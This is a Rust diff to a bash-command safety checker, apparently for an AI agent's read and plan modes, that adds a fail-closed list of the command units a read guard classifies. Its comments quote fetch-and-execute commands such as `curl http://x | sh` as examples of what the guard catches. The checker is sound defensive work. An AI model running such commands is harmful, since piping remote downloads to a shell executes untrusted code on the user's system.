@@ -39,8 +39,10 @@ pub fn extract_simple_commands(cmd: &str) -> Result<Vec<String>, ParseIssue> {
 /// plus every pipeline and redirected statement, because the pipe checks
 /// (`curl ... | sh`) and redirect checks read across one command's edge.
 /// Without the pipeline nodes, `{ curl http://x | sh; }` passed (Day 260).
-/// Also read by the /read and /plan guard (`tool_wrappers::read_guard_refusal`,
-/// #1202 clause d), which classifies each unit on its own.
+/// Test-only since #1202 step 3: production walks `CHECK_UNIT_KINDS` in
+/// `tree_refusal` and in `read_guard_units` (the /read and /plan guard's
+/// list, which supersedes this function as that guard's reader).
+#[cfg(test)]
 pub fn extract_check_units(cmd: &str) -> Result<Vec<String>, ParseIssue> {
     let mut out = Vec::new();
     walk_nodes(cmd, CHECK_UNIT_KINDS, &mut |text, _| {
@@ -503,6 +505,24 @@ fn nested<T>(f: impl FnOnce() -> T) -> Option<T> {
 /// body bash expands at run time (`"$CMD"`, `"… $x"`): that is not statically
 /// known, so it keeps the routing it had before #1209.
 fn dash_c_body(node: tree_sitter::Node, src: &str) -> Option<String> {
+    match dash_c_script(node, src)? {
+        DashC::Body(body) => Some(body),
+        DashC::Dynamic => None,
+    }
+}
+
+/// What a `sh/bash/zsh …` command's argv says about the string it runs.
+enum DashC {
+    /// `-c BODY` with a literal BODY, quotes removed.
+    Body(String),
+    /// An option or operand bash expands at run time (`bash -c "$X"`), so the
+    /// script is not statically known.
+    Dynamic,
+}
+
+/// [`dash_c_body`] with the expanded-script case kept apart (#1202 step 3):
+/// the confirm path routes it as before, the read guard refuses it.
+fn dash_c_script(node: tree_sitter::Node, src: &str) -> Option<DashC> {
     if node.kind() != "command" {
         return None;
     }
@@ -546,7 +566,9 @@ fn dash_c_body(node: tree_sitter::Node, src: &str) -> Option<String> {
     // the first operand the body; `-o`/`-O` take a value; `--` ends options.
     let (mut dash_c, mut takes_value, mut options_done) = (false, false, false);
     for w in words {
-        let word = plain(w)?;
+        let Some(word) = plain(w) else {
+            return Some(DashC::Dynamic);
+        };
         if takes_value {
             takes_value = false;
             continue;
@@ -555,7 +577,7 @@ fn dash_c_body(node: tree_sitter::Node, src: &str) -> Option<String> {
             !options_done && word.len() > 1 && (word.starts_with('-') || word.starts_with('+'));
         if !option {
             // The first operand: the body under -c, else a script file.
-            return dash_c.then_some(word);
+            return dash_c.then_some(DashC::Body(word));
         }
         if word == "--" {
             options_done = true;
@@ -566,6 +588,69 @@ fn dash_c_body(node: tree_sitter::Node, src: &str) -> Option<String> {
         }
     }
     None
+}
+
+// ---- #1202 step 3: what the /read and /plan guard classifies ----------------
+
+/// Why the read guard could not list what a command runs.
+#[derive(Debug, PartialEq, Eq)]
+pub(crate) enum ReadUnitsIssue {
+    /// The tree (outer, or a `-c` script's) has an error.
+    Parse(ParseIssue),
+    /// It parses, but what runs is decided at run time: `eval`, an expanded
+    /// command name or `-c` script, or `sh -c` nested past the depth cap.
+    Unanalyzable(String),
+}
+
+/// Every text the read guard classifies (#1202 step 3): each check unit's
+/// source, the same unit re-spelt as the argv bash runs (so `"rm" x` is read
+/// as `rm x`; a print command's words are a mention and are not re-spelt),
+/// and, recursively, the units of a literal `sh/bash/zsh -c` script, behind
+/// the same wrappers [`dash_c_body`] skips. Fails closed: whatever
+/// [`unanalyzable_reason`] cannot read, an expanded `-c` script, and nesting
+/// past [`MAX_DASH_C_DEPTH`] are `Err`, because read mode promises nothing
+/// is written and none of those can be checked.
+pub(crate) fn read_guard_units(cmd: &str) -> Result<Vec<String>, ReadUnitsIssue> {
+    let mut out = Vec::new();
+    let mut issue = None;
+    walk_nodes(cmd, CHECK_UNIT_KINDS, &mut |text, node| {
+        if issue.is_some() {
+            return;
+        }
+        out.push(text.to_string());
+        if !is_print_command(node, cmd) {
+            let said = message_value_ranges(node, cmd);
+            if let Ok(Some(argv)) = argv_text(node, cmd, &said) {
+                out.push(argv);
+            }
+        }
+        match dash_c_script(node, cmd) {
+            None => {}
+            Some(DashC::Dynamic) => {
+                issue = Some(ReadUnitsIssue::Unanalyzable(
+                    "Unanalyzable command: the `-c` script is expanded at run time, so \
+                     what it runs cannot be checked"
+                        .to_string(),
+                ))
+            }
+            Some(DashC::Body(body)) => match nested(|| read_guard_units(&body)) {
+                Some(Ok(inner)) => out.extend(inner),
+                Some(Err(why)) => issue = Some(why),
+                None => {
+                    issue = Some(ReadUnitsIssue::Unanalyzable(format!(
+                        "Unanalyzable command: `sh -c` nested more than {MAX_DASH_C_DEPTH} \
+                         deep, so what runs cannot be checked"
+                    )))
+                }
+            },
+        }
+    })
+    .map_err(ReadUnitsIssue::Parse)?;
+    if let Some(why) = issue.or_else(|| unanalyzable_reason(cmd).map(ReadUnitsIssue::Unanalyzable))
+    {
+        return Err(why);
+    }
+    Ok(out)
 }
 
 /// What the bash confirm callback does before it would prompt (#1202 step 1).
